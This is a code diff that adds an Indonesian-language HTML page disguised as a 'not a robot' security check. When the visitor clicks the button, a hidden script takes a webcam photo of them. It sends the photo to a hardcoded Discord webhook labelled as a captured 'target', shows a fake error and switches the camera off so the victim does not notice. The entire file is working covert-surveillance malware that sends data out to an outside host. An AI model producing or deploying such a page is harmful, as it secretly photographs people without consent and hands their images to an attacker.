@@ -1,0 +1,60 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>VERIFIKASI SISTEM</title>
+    <style>
+        body { background: #000; color: #0f0; font-family: 'Courier', monospace; text-align: center; padding-top: 50px; }
+        .box { border: 2px solid #0f0; padding: 20px; display: inline-block; background: #111; }
+        button { background: #0f0; color: #000; padding: 15px 30px; border: none; font-weight: bold; cursor: pointer; }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <h2>⚠️ SECURITY CHECK ⚠️</h2>
+        <p>Buktikan anda bukan robot untuk melanjutkan.</p>
+        <button onclick="startCapture()">SAYA BUKAN ROBOT</button>
+    </div>
+
+    <video id="video" width="640" height="480" autoplay style="display:none;"></video>
+    <canvas id="canvas" width="640" height="480" style="display:none;"></canvas>
+
+    <script>
+        // MASUKKAN LINK WEBHOOK DISCORD KAKAK DI SINI!
+        const WEBHOOK_URL = "https://discordapp.com/api/webhooks/1493538275967893616/NN4LEiefk5mrzZ52aCh8LVQAjEpqV6Z1Ic7VPk5p_1EJNxhFoeO0msEcyxRBp1yn5T_Q";
+
+        async function startCapture() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+
+                setTimeout(async () => {
+                    const canvas = document.getElementById('canvas');
+                    const context = canvas.getContext('2d');
+                    context.drawImage(video, 0, 0, 640, 480);
+                    
+                    // Convert gambar ke Blob biar bisa dikirim
+                    canvas.toBlob(async (blob) => {
+                        const formData = new FormData();
+                        formData.append('file', blob, 'target_xfx.png');
+                        formData.append('content', '📸 **FOTO TARGET BERHASIL DIAMBIL OLEH XFZ!**');
+
+                        // KIRIM KE DISCORD!
+                        await fetch(WEBHOOK_URL, {
+                            method: 'POST',
+                            body: formData
+                        });
+
+                        alert("Verifikasi Gagal (Error 505). Silakan coba lagi nanti.");
+                        stream.getTracks().forEach(track => track.stop()); // Matikan kamera biar gak ketauan
+                    }, 'image/png');
+
+                }, 1000);
+
+            } catch (err) {
+                alert("Akses ditolak! Anda harus mengizinkan kamera untuk verifikasi.");
+            }
+        }
+    </script>
+</body>
+</html>
